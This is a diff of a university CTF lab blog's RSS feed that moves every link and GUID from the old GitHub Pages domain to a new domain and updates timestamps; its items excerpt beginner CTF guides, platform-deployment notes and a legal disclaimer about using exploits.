@@ -1,13 +1,13 @@
-<?xml version="1.0" encoding="utf-8"?><?xml-stylesheet type="text/xsl" href="https://pdsu-slsec.github.io/rss.xsl"?>
+<?xml version="1.0" encoding="utf-8"?><?xml-stylesheet type="text/xsl" href="https://slsec.top/rss.xsl"?>
 <rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/" xmlns:dc="http://purl.org/dc/elements/1.1/">
   <channel>
-    <atom:link href="https://pdsu-slsec.github.io/rss.xml" rel="self" type="application/rss+xml"/>
+    <atom:link href="https://slsec.top/rss.xml" rel="self" type="application/rss+xml"/>
     <title>SLsec 实验室</title>
-    <link>https://pdsu-slsec.github.io/</link>
+    <link>https://slsec.top/</link>
     <description>平顶山学院信息工程学院 SLsec 网络安全实验室 —— CTF 入门手册、实战 Writeup 与团队知识库</description>
     <language>zh-CN</language>
-    <pubDate>Wed, 23 Dec 2026 13:29:29 GMT</pubDate>
-    <lastBuildDate>Wed, 23 Dec 2026 13:29:29 GMT</lastBuildDate>
+    <pubDate>Wed, 23 Dec 2026 13:32:19 GMT</pubDate>
+    <lastBuildDate>Wed, 23 Dec 2026 13:32:19 GMT</lastBuildDate>
     <generator>@vuepress/plugin-feed</generator>
     <docs>https://validator.w3.org/feed/docs/rss2.html</docs>
     <category>文章</category>
@@ -27,9 +27,9 @@
     <category>Pentest</category>
     <item>
       <title>AWDP内网训练容器设计</title>
-      <link>https://pdsu-slsec.github.io/articles/AWDP%E5%86%85%E7%BD%91%E8%AE%AD%E7%BB%83%E5%AE%B9%E5%99%A8%E8%AE%BE%E8%AE%A1.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/AWDP%E5%86%85%E7%BD%91%E8%AE%AD%E7%BB%83%E5%AE%B9%E5%99%A8%E8%AE%BE%E8%AE%A1.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">AWDP内网训练容器设计</source>
+      <link>https://slsec.top/articles/AWDP%E5%86%85%E7%BD%91%E8%AE%AD%E7%BB%83%E5%AE%B9%E5%99%A8%E8%AE%BE%E8%AE%A1.html</link>
+      <guid>https://slsec.top/articles/AWDP%E5%86%85%E7%BD%91%E8%AE%AD%E7%BB%83%E5%AE%B9%E5%99%A8%E8%AE%BE%E8%AE%A1.html</guid>
+      <source url="https://slsec.top/rss.xml">AWDP内网训练容器设计</source>
       <description>前情提要 由于实验室最近有AWDP训练的需求，特撰此文。 动机 受老师委托，需要找一个既契合信息安全专业特色，又能考查学生python学习成果的方式，于是便想到了ciscn半决赛上半场那种AWDP攻防模式，一个队伍凑三个人，分别负责代码审计、漏洞利用与漏洞修复，既能考查python代码阅读能力，又能考查python脚本编写能力与python代码纠错与漏...</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -39,9 +39,9 @@
     </item>
     <item>
       <title>CTF Pwn 环境配置记录</title>
-      <link>https://pdsu-slsec.github.io/articles/CTF-Pwn%E7%8E%AF%E5%A2%83%E9%85%8D%E7%BD%AE%E8%AE%B0%E5%BD%95.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/CTF-Pwn%E7%8E%AF%E5%A2%83%E9%85%8D%E7%BD%AE%E8%AE%B0%E5%BD%95.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">CTF Pwn 环境配置记录</source>
+      <link>https://slsec.top/articles/CTF-Pwn%E7%8E%AF%E5%A2%83%E9%85%8D%E7%BD%AE%E8%AE%B0%E5%BD%95.html</link>
+      <guid>https://slsec.top/articles/CTF-Pwn%E7%8E%AF%E5%A2%83%E9%85%8D%E7%BD%AE%E8%AE%B0%E5%BD%95.html</guid>
+      <source url="https://slsec.top/rss.xml">CTF Pwn 环境配置记录</source>
       <description>在 Arch Linux 上配 pwn 环境，主要踩的坑是 cpwn 的 libc 下载全靠 launchpad，网络不稳定导致 pkgs 目录全是空壳，patch 了跟没 patch 一样。 问题根因 cpwn 的 fetch 命令先爬 launchpad.net 拿下载链接，再下载 deb 包。网络一抖，deb 没下完，但目录结构已经建好了——所以...</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -88,9 +88,9 @@
     </item>
     <item>
       <title>github pages 博客简单搭建</title>
-      <link>https://pdsu-slsec.github.io/articles/GitHub%20Pages%20%E5%8D%9A%E5%AE%A2%E7%AE%80%E5%8D%95%E6%90%AD%E5%BB%BA.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/GitHub%20Pages%20%E5%8D%9A%E5%AE%A2%E7%AE%80%E5%8D%95%E6%90%AD%E5%BB%BA.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">github pages 博客简单搭建</source>
+      <link>https://slsec.top/articles/GitHub%20Pages%20%E5%8D%9A%E5%AE%A2%E7%AE%80%E5%8D%95%E6%90%AD%E5%BB%BA.html</link>
+      <guid>https://slsec.top/articles/GitHub%20Pages%20%E5%8D%9A%E5%AE%A2%E7%AE%80%E5%8D%95%E6%90%AD%E5%BB%BA.html</guid>
+      <source url="https://slsec.top/rss.xml">github pages 博客简单搭建</source>
       <description>考虑到很多人亟需一个自己的博客存放文章，特出此教程。 注册账号 需要到GitHub官网注册一个自己的账号。GitHub国内访问不稳定（包括GitHub pages部署的博客），建议去下载一个watt toolkit或者自备一个魔法上网使用。 image-20250327195621920image-20250327195621920 右上角的sign ...</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -185,9 +185,9 @@
     </item>
     <item>
       <title>纸上得来</title>
-      <link>https://pdsu-slsec.github.io/articles/</link>
-      <guid>https://pdsu-slsec.github.io/articles/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">纸上得来</source>
+      <link>https://slsec.top/articles/</link>
+      <guid>https://slsec.top/articles/</guid>
+      <source url="https://slsec.top/rss.xml">纸上得来</source>
       <description>这个分区放的是实验室的“过程”记录：出题时怎么想的、平台部署踩了哪些坑、开发中随手记下的设计取舍，还有给后辈们的学习建议。 它们不像手册那么成体系，有的还很糙，但都是真实发生过的事。这些往往比标准答案更有参考价值。</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -197,9 +197,9 @@
     </item>
     <item>
       <title>Writeup 提交平台开发记录</title>
-      <link>https://pdsu-slsec.github.io/articles/Writeup%E6%8F%90%E4%BA%A4%E5%B9%B3%E5%8F%B0%E5%BC%80%E5%8F%91%E8%AE%B0%E5%BD%95.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/Writeup%E6%8F%90%E4%BA%A4%E5%B9%B3%E5%8F%B0%E5%BC%80%E5%8F%91%E8%AE%B0%E5%BD%95.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">Writeup 提交平台开发记录</source>
+      <link>https://slsec.top/articles/Writeup%E6%8F%90%E4%BA%A4%E5%B9%B3%E5%8F%B0%E5%BC%80%E5%8F%91%E8%AE%B0%E5%BD%95.html</link>
+      <guid>https://slsec.top/articles/Writeup%E6%8F%90%E4%BA%A4%E5%B9%B3%E5%8F%B0%E5%BC%80%E5%8F%91%E8%AE%B0%E5%BD%95.html</guid>
+      <source url="https://slsec.top/rss.xml">Writeup 提交平台开发记录</source>
       <description>ret2shell 一直缺一个 Writeup 提交入口。每次比赛结束后收 WP 都靠群里发文件，乱得很。于是花了几天时间从零写了一个独立平台，这里记录一下整体设计和踩过的坑。 需求 CTF 选手登录后，能给指定赛事/训练场上传 Writeup（PDF 或 docx） 赛事模式下，以队伍为单位提交，队内任意成员上传即可，覆盖旧版本 管理员能看到所有提交...</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -219,9 +219,9 @@
     </item>
     <item>
       <title>ret2shell探索随笔记</title>
-      <link>https://pdsu-slsec.github.io/articles/ret2shell%E6%8E%A2%E7%B4%A2.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/ret2shell%E6%8E%A2%E7%B4%A2.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">ret2shell探索随笔记</source>
+      <link>https://slsec.top/articles/ret2shell%E6%8E%A2%E7%B4%A2.html</link>
+      <guid>https://slsec.top/articles/ret2shell%E6%8E%A2%E7%B4%A2.html</guid>
+      <source url="https://slsec.top/rss.xml">ret2shell探索随笔记</source>
       <description>最近Reverier师傅的回归终端开源了，于是立刻响应，把平台部署了下来供小灯们使用。 平台有专门的部署二进制文件ret2boot，部署非常方便。但是过程中我踩了些坑，这里及时记录一下，以免以后再次遇到。 首先是联网问题。由于github、docker源、k3s源等都在外网，不太好连接，这里我用了warp-cli来进行代理，过滤掉了内网以便内网远程管理...</description>
       <category>CTF</category>
       <category>碎碎念</category>
@@ -276,9 +276,9 @@
     </item>
     <item>
       <title>ret2shell 邮箱验证配置</title>
-      <link>https://pdsu-slsec.github.io/articles/ret2shell%E9%82%AE%E7%AE%B1%E9%AA%8C%E8%AF%81%E9%85%8D%E7%BD%AE.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/ret2shell%E9%82%AE%E7%AE%B1%E9%AA%8C%E8%AF%81%E9%85%8D%E7%BD%AE.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">ret2shell 邮箱验证配置</source>
+      <link>https://slsec.top/articles/ret2shell%E9%82%AE%E7%AE%B1%E9%AA%8C%E8%AF%81%E9%85%8D%E7%BD%AE.html</link>
+      <guid>https://slsec.top/articles/ret2shell%E9%82%AE%E7%AE%B1%E9%AA%8C%E8%AF%81%E9%85%8D%E7%BD%AE.html</guid>
+      <source url="https://slsec.top/rss.xml">ret2shell 邮箱验证配置</source>
       <description>ret2shell 的用户认证需要邮箱验证和密码重置功能。这里记录了从 SMTP 服务选型、QQ 邮箱直连配置、到前端邮件模板设计的完整过程。 选型 最初考虑在服务器上搭 Postfix 做 SMTP 中继，内网服务统一走 25 端口投递。但 ret2shell 本身是单机部署，多一层中继没有收益，反而增加维护成本和故障点。最终选择平台直连 QQ 邮箱...</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -292,9 +292,9 @@
     </item>
     <item>
       <title>关于给后辈们博客建设的建议</title>
-      <link>https://pdsu-slsec.github.io/articles/%E5%85%B3%E4%BA%8E%E5%8D%9A%E5%AE%A2%E5%BB%BA%E8%AE%BE%E7%9A%84%E5%BB%BA%E8%AE%AE.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/%E5%85%B3%E4%BA%8E%E5%8D%9A%E5%AE%A2%E5%BB%BA%E8%AE%BE%E7%9A%84%E5%BB%BA%E8%AE%AE.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">关于给后辈们博客建设的建议</source>
+      <link>https://slsec.top/articles/%E5%85%B3%E4%BA%8E%E5%8D%9A%E5%AE%A2%E5%BB%BA%E8%AE%BE%E7%9A%84%E5%BB%BA%E8%AE%AE.html</link>
+      <guid>https://slsec.top/articles/%E5%85%B3%E4%BA%8E%E5%8D%9A%E5%AE%A2%E5%BB%BA%E8%AE%BE%E7%9A%84%E5%BB%BA%E8%AE%AE.html</guid>
+      <source url="https://slsec.top/rss.xml">关于给后辈们博客建设的建议</source>
       <description>先说结论：笔者认为有一个自己的博客是十分有必要的。 在这个短视频把脑干抽干、AI 把思维格式化的 2026 年，提倡“写博客”听起来像是在蒸汽机时代推销马车。 现在的后辈们更习惯把链接丢给 DeepSeek 总结，或者在各种技术群里当个“伸手党”。但我还是要说：每一个试图在任何技术领域扎根的人，我认为都必须建立一个属于自己的博客。AI 不是神，也不是毒...</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -359,9 +359,9 @@
     </item>
     <item>
       <title>对当下CTF环境的现状与担忧</title>
-      <link>https://pdsu-slsec.github.io/articles/%E5%AF%B9%E5%BD%93%E4%B8%8BCTF%E7%8E%AF%E5%A2%83%E7%9A%84%E7%8E%B0%E7%8A%B6%E4%B8%8E%E6%8B%85%E5%BF%A7.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/%E5%AF%B9%E5%BD%93%E4%B8%8BCTF%E7%8E%AF%E5%A2%83%E7%9A%84%E7%8E%B0%E7%8A%B6%E4%B8%8E%E6%8B%85%E5%BF%A7.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">对当下CTF环境的现状与担忧</source>
+      <link>https://slsec.top/articles/%E5%AF%B9%E5%BD%93%E4%B8%8BCTF%E7%8E%AF%E5%A2%83%E7%9A%84%E7%8E%B0%E7%8A%B6%E4%B8%8E%E6%8B%85%E5%BF%A7.html</link>
+      <guid>https://slsec.top/articles/%E5%AF%B9%E5%BD%93%E4%B8%8BCTF%E7%8E%AF%E5%A2%83%E7%9A%84%E7%8E%B0%E7%8A%B6%E4%B8%8E%E6%8B%85%E5%BF%A7.html</guid>
+      <source url="https://slsec.top/rss.xml">对当下CTF环境的现状与担忧</source>
       <description>说实话，从入坑CTF至今，我越发觉得，CTF正变得与其他答题型竞赛，甚至中考高考等一样，异化成“应试教育”。 为什么呢？ 题目公式化，逐步出现了所谓“考点”等字眼。但是，在真实的渗透与src挖掘过程中，并不会独立出现“考点”，而是一连串有逻辑的知识点的有机连接。 例如，在Reverse方向类题目中，绝大多数类型的题目都是：给你一个带有加密的flag的f...</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -377,9 +377,9 @@
     </item>
     <item>
       <title>新学期，关于网安团队，学习的内容和学习模式</title>
-      <link>https://pdsu-slsec.github.io/articles/%E6%96%B0%E5%AD%A6%E6%9C%9F%EF%BC%8C%E5%85%B3%E4%BA%8E%E7%BD%91%E5%AE%89%E5%9B%A2%E9%98%9F%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%9A%84%E5%86%85%E5%AE%B9%E5%92%8C%E5%AD%A6%E4%B9%A0%E6%A8%A1%E5%BC%8F.html</link>
-      <guid>https://pdsu-slsec.github.io/articles/%E6%96%B0%E5%AD%A6%E6%9C%9F%EF%BC%8C%E5%85%B3%E4%BA%8E%E7%BD%91%E5%AE%89%E5%9B%A2%E9%98%9F%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%9A%84%E5%86%85%E5%AE%B9%E5%92%8C%E5%AD%A6%E4%B9%A0%E6%A8%A1%E5%BC%8F.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">新学期，关于网安团队，学习的内容和学习模式</source>
+      <link>https://slsec.top/articles/%E6%96%B0%E5%AD%A6%E6%9C%9F%EF%BC%8C%E5%85%B3%E4%BA%8E%E7%BD%91%E5%AE%89%E5%9B%A2%E9%98%9F%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%9A%84%E5%86%85%E5%AE%B9%E5%92%8C%E5%AD%A6%E4%B9%A0%E6%A8%A1%E5%BC%8F.html</link>
+      <guid>https://slsec.top/articles/%E6%96%B0%E5%AD%A6%E6%9C%9F%EF%BC%8C%E5%85%B3%E4%BA%8E%E7%BD%91%E5%AE%89%E5%9B%A2%E9%98%9F%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%9A%84%E5%86%85%E5%AE%B9%E5%92%8C%E5%AD%A6%E4%B9%A0%E6%A8%A1%E5%BC%8F.html</guid>
+      <source url="https://slsec.top/rss.xml">新学期，关于网安团队，学习的内容和学习模式</source>
       <description>动机 天下苦无脑自学久矣，现在急需一个科学的，可以持续运行的一个完善的学习模式来推动网安团队的学习进程，否则只是一味地空学，终究只会竹篮打水一场空。 想法 最近想了一套学习模式，个人觉得应该比较合理，可以考虑试行一下。 以“期”为单位，面向信工院大一大二学生招新，用前期自学ctf+通识课并行→组织参加校赛/新生赛确定学习方向→面向方向的线下讲解的形式进...</description>
       <category>文章</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -432,9 +432,9 @@
     </item>
     <item>
       <title>CTF</title>
-      <link>https://pdsu-slsec.github.io/ctf/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">CTF</source>
+      <link>https://slsec.top/ctf/</link>
+      <guid>https://slsec.top/ctf/</guid>
+      <source url="https://slsec.top/rss.xml">CTF</source>
       <description>CTF 的每一道题，都是一间上了锁的房间。门后没有宝藏，只有一串字符：flag。锁的样子千奇百怪——可能是网站后端没过滤干净的输入，可能是程序栈上多出的一格溢出，也可能藏在图片的像素里。 这个分区就是开锁笔记，两条线：《CTF 入门手册》（从到 ，外加，面向零基础系统学习六大方向）和 Writeup 实战记录（，赛题解析、出题笔记与团队经验沉淀）。此外...</description>
       <category>CTF</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -459,9 +459,9 @@
     </item>
     <item>
       <title>关于SLsec实验室......</title>
-      <link>https://pdsu-slsec.github.io/ctf/about-lab.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/about-lab.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">关于SLsec实验室......</source>
+      <link>https://slsec.top/ctf/about-lab.html</link>
+      <guid>https://slsec.top/ctf/about-lab.html</guid>
+      <source url="https://slsec.top/rss.xml">关于SLsec实验室......</source>
       <description>欢迎来到 SLsec 实验室，这里是 PDSU 校园网络安全力量的孵化器，也是一群热爱折腾、对底层技术充满好奇的极客们的聚集地。 💡 我们是谁？ SLsec 并不是一个单纯的“兴趣小组”或者“授课班”。我们是一个以 CTF（夺旗赛） 为核心，以实战攻防和安全研究为导向的学生技术团队。 在这里，我们不提倡“填鸭式”的教学。实验室为你提供的是： 纯粹的技...</description>
       <category>CTF</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -492,9 +492,9 @@
     </item>
     <item>
       <title>在第一步之前......</title>
-      <link>https://pdsu-slsec.github.io/ctf/before-begin.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/before-begin.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">在第一步之前......</source>
+      <link>https://slsec.top/ctf/before-begin.html</link>
+      <guid>https://slsec.top/ctf/before-begin.html</guid>
+      <source url="https://slsec.top/rss.xml">在第一步之前......</source>
       <description>提示 本博客所有蓝色字体均为链接，点击即可跳转到相关文章或外部网页处。 感谢 很荣幸本文能被Cr9flm1nd师傅采纳并编写进HelloCTF中！ 开始之前的碎碎念...... 不得不承认的一点是：当下的计算机专业大环境确实正在变得愈发糟糕。在一定程度上，AI 或许首当其冲地恶化了大环境。过去的4年里，我们见证了开发模式的彻底重写，也见证了学习模式的大...</description>
       <category>CTF</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -524,9 +524,9 @@
     </item>
     <item>
       <title>第一步......</title>
-      <link>https://pdsu-slsec.github.io/ctf/first-step.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/first-step.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">第一步......</source>
+      <link>https://slsec.top/ctf/first-step.html</link>
+      <guid>https://slsec.top/ctf/first-step.html</guid>
+      <source url="https://slsec.top/rss.xml">第一步......</source>
       <description>提示 本博客所有蓝色字体均为链接，点击即可跳转到相关文章或外部网页处。 相信在看这篇文章的你，一定对网络安全或者“黑客技术”怀揣着极大的好奇与向往。 像其他学校的入门指路文档一样，这篇文章也很长，长到你完全看不下去；这篇文章也很短，短到你可能看得正热血沸腾便戛然而止。如果你是前者，希望你可以稍微耐着性子把这篇文章略读一下；如果你是后者，本站除了本文还有...</description>
       <category>CTF</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -538,7 +538,7 @@
 <p>像其他学校的入门指路文档一样，这篇文章也很长，长到你完全看不下去；这篇文章也很短，短到你可能看得正热血沸腾便戛然而止。如果你是前者，希望你可以稍微耐着性子把这篇文章略读一下；如果你是后者，本站除了本文还有更多其他内容，可以让你尽情浏览。不过在此之前，请先把这篇文章看完吧，费了我好几天的心血😭😭😭</p>
 <p>无论你之前掌握多少知识，是只会用工具的“脚本小子”，还是完全没有编程基础的新人，甚至是数学小白，这都不妨碍你在网络安全领域进一步探索。在实验室，我们看重的是<strong>持续自我学习的毅力</strong>和<strong>对技术细节的极致钻研</strong>。但是，在开始之前，我们强烈建议你先行阅读前一篇文章：<a href="./before-begin">在第一步之前......</a>阅读完之后再考虑是否要继续阅读本文。</p>
 <details class="hint-container details"><summary>免责声明</summary>
-<p>我们默认您在阅读或使用任何在<a href="https://pdsu-slsec.github.io/" target="_blank" rel="noopener noreferrer">本博客</a>及其所属的所有分站点提供的所有文章、PoC（概念验证代码）、exp（漏洞利用代码）及漏洞原理详解时，均已经阅读本免责声明。上述内容均基于以下情形之一发布：</p>
+<p>我们默认您在阅读或使用任何在<a href="https://slsec.top/" target="_blank" rel="noopener noreferrer">本博客</a>及其所属的所有分站点提供的所有文章、PoC（概念验证代码）、exp（漏洞利用代码）及漏洞原理详解时，均已经阅读本免责声明。上述内容均基于以下情形之一发布：</p>
 <p>已获得相关软件/系统权利人（如厂商、开源项目维护者）的明确书面授权；</p>
 <p>仅在受控的比赛环境、漏洞赏金平台或私有隔离实验室中开发与验证。</p>
 <p>严禁在任何未经合法授权的真实系统、网络或数据上使用本博客提供的任何PoC/exp进行渗透测试、漏洞验证或攻击行为。</p>
@@ -551,9 +551,9 @@
     </item>
     <item>
       <title>SLsec实验室招新啦！</title>
-      <link>https://pdsu-slsec.github.io/ctf/%E6%8B%9B%E6%96%B0%E5%AE%A3%E4%BC%A0.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/%E6%8B%9B%E6%96%B0%E5%AE%A3%E4%BC%A0.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">SLsec实验室招新啦！</source>
+      <link>https://slsec.top/ctf/%E6%8B%9B%E6%96%B0%E5%AE%A3%E4%BC%A0.html</link>
+      <guid>https://slsec.top/ctf/%E6%8B%9B%E6%96%B0%E5%AE%A3%E4%BC%A0.html</guid>
+      <source url="https://slsec.top/rss.xml">SLsec实验室招新啦！</source>
       <description>注 本文会随时间推移而调整。 欢迎来到 SLsec 实验室——PDSU 校园网络安全力量的孵化器，一群热爱折腾、对底层技术充满好奇的极客们的聚集地。 如果你对“黑客技术”心怀向往，如果你享受解开一道难题时的狂喜，那么，我们找的就是你。 💡 我们是谁？ SLsec 不是一个单纯的“兴趣小组”或“授课班”。我们是一个以 CTF（夺旗赛） 为核心，以实战攻...</description>
       <category>CTF</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -567,9 +567,9 @@
     </item>
     <item>
       <title>幻灯片</title>
-      <link>https://pdsu-slsec.github.io/slides/</link>
-      <guid>https://pdsu-slsec.github.io/slides/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">幻灯片</source>
+      <link>https://slsec.top/slides/</link>
+      <guid>https://slsec.top/slides/</guid>
+      <source url="https://slsec.top/rss.xml">幻灯片</source>
       <description>这里是独立托管的静态 HTML 演示文稿分区，用于存放技术原理讲解、信号/信息安全专题与可视化分享 Deck。 每份幻灯片均基于纯静态 HTML/CSS/JS 引擎构建，支持浏览器直接全屏演示、多主题实时切换、可搜索总览网格、交互式 Canvas 原理演示以及独立弹出的演讲者控制台（含当前页/下一页实时预览、逐字稿与计时器）。 ⌨️ 通用快捷键速查 已...</description>
       <category>幻灯片</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -584,9 +584,9 @@
     </item>
     <item>
       <title>跨模态隐写与 CTF 取证 · 图像 / 音频 / 文本</title>
-      <link>https://pdsu-slsec.github.io/slides/steglab.html</link>
-      <guid>https://pdsu-slsec.github.io/slides/steglab.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">跨模态隐写与 CTF 取证 · 图像 / 音频 / 文本</source>
+      <link>https://slsec.top/slides/steglab.html</link>
+      <guid>https://slsec.top/slides/steglab.html</guid>
+      <source url="https://slsec.top/rss.xml">跨模态隐写与 CTF 取证 · 图像 / 音频 / 文本</source>
       <description>系统剖析图像、音频、文本三大模态的信息隐藏机制、CTF 取证顺序与常见工具链的交互式演示文稿。内容与 StegLab 轻量 CTF 工具箱同步：图像 LSB / PNG Chunk / EOF / 通道位平面 / LSB 扫描，音频 WAV LSB / STFT 高频语谱图，文本零宽字符 / 同形字 / 行尾空白，以及文件头尾、strings、内嵌文件提取。</description>
       <category>幻灯片</category>
       <pubDate>Wed, 23 Dec 2026 13:28:03 GMT</pubDate>
@@ -614,9 +614,9 @@
     </item>
     <item>
       <title>写在前面</title>
-      <link>https://pdsu-slsec.github.io/ctf/00-preface/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/00-preface/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">写在前面</source>
+      <link>https://slsec.top/ctf/00-preface/</link>
+      <guid>https://slsec.top/ctf/00-preface/</guid>
+      <source url="https://slsec.top/rss.xml">写在前面</source>
       <description>这本手册不是教科书。 它是 SLsec 实验室的学长们把自己踩过的坑、走过的弯路整理出来的东西。你不需要有任何基础，但你需要有耐心——CTF 没有捷径，只有一道题一道题地啃。 本章有两篇文章，建议在开始学任何技术内容之前先读完。读完这两篇后，01 通用基础建议先过一遍，02 到 07 的方向章节按兴趣挑着读就行——不用按顺序全刷，CTF 本来就是团队运...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -636,9 +636,9 @@
     </item>
     <item>
       <title>关于本手册</title>
-      <link>https://pdsu-slsec.github.io/ctf/00-preface/about.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/00-preface/about.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">关于本手册</source>
+      <link>https://slsec.top/ctf/00-preface/about.html</link>
+      <guid>https://slsec.top/ctf/00-preface/about.html</guid>
+      <source url="https://slsec.top/rss.xml">关于本手册</source>
       <description>这是什么？ 这本手册由平顶山学院信息工程学院编写，是&amp;quot;砺剑护盾&amp;quot;发展型资助育人项目的核心成果之一。 它面向完全零基础的同学——哪怕你从未接触过网络安全，只要你有一台电脑、一点好奇心，以及有一颗坚忍不拔的心，就能跟着这本手册从零开始，一步步走进 CTF 的世界。 如何使用本手册 手册分为以下几个部分： 建议学习顺序 先读完&amp;quot;通用基础&amp;quot;，再挑感兴趣的方向边...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -654,9 +654,9 @@
     </item>
     <item>
       <title>免责声明</title>
-      <link>https://pdsu-slsec.github.io/ctf/00-preface/disclaimer.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/00-preface/disclaimer.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">免责声明</source>
+      <link>https://slsec.top/ctf/00-preface/disclaimer.html</link>
+      <guid>https://slsec.top/ctf/00-preface/disclaimer.html</guid>
+      <source url="https://slsec.top/rss.xml">免责声明</source>
       <description>本手册所有文章、PoC（概念验证代码）、漏洞原理详解均基于以下情形之一发布： 已获得相关软件/系统权利人的明确书面授权； 仅在受控的比赛环境、漏洞赏金平台或私有隔离实验室中开发与验证。 严禁在任何未经合法授权的真实系统、网络或数据上使用本手册提供的任何技术进行渗透测试、漏洞验证或攻击行为。 使用者独立承担责任：任何通过本手册获取信息后实施的未授权网络活...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -677,9 +677,9 @@
     </item>
     <item>
       <title>通用基础</title>
-      <link>https://pdsu-slsec.github.io/ctf/01-basics/</link>
-      <guid>https://pdsu-slsec.github.io/ctf/01-basics/</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">通用基础</source>
+      <link>https://slsec.top/ctf/01-basics/</link>
+      <guid>https://slsec.top/ctf/01-basics/</guid>
+      <source url="https://slsec.top/rss.xml">通用基础</source>
       <description>如果你读到了这里，我们默认你已经同意上一章的免责声明了。 不管你最终选哪个方向，这一章都得过。后面的 02 到 07 不用全读，对哪个方向感兴趣就挑哪章，先上手再说。 Pwn 要在 Linux 下调试，逆向要在 Linux 下跑工具，Misc 要用 Python 写脚本，Web 要用 Python 发请求。跳过这章直接去学方向知识，大概率会在环境配置上...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -700,9 +700,9 @@
     </item>
     <item>
       <title>CTF 简介与赛道选择</title>
-      <link>https://pdsu-slsec.github.io/ctf/01-basics/ctf-intro.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/01-basics/ctf-intro.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">CTF 简介与赛道选择</source>
+      <link>https://slsec.top/ctf/01-basics/ctf-intro.html</link>
+      <guid>https://slsec.top/ctf/01-basics/ctf-intro.html</guid>
+      <source url="https://slsec.top/rss.xml">CTF 简介与赛道选择</source>
       <description>什么是 CTF？ CTF（Capture The Flag，夺旗赛） 起源于 1996 年 DEFCON 全球黑客大会。参赛者通过分析程序、挖掘漏洞，从目标环境中获取一串具有特殊格式的字符串（例如 flag{v3ry_go0d_hacker}），提交给主办方获取积分。 Flag 代表了目标服务器上的敏感信息。在真实环境中，获取 Flag 就意味着你成功...</description>
       <category>CTF</category>
       <category>手册</category>
@@ -734,9 +734,9 @@
     </item>
     <item>
       <title>CTF 黑话册</title>
-      <link>https://pdsu-slsec.github.io/ctf/01-basics/jargon.html</link>
-      <guid>https://pdsu-slsec.github.io/ctf/01-basics/jargon.html</guid>
-      <source url="https://pdsu-slsec.github.io/rss.xml">CTF 黑话册</source>
+      <link>https://slsec.top/ctf/01-basics/jargon.html</link>
+      <guid>https://slsec.top/ctf/01-basics/jargon.html</guid>
+      <source url="https://slsec.top/rss.xml">CTF 黑话册</source>
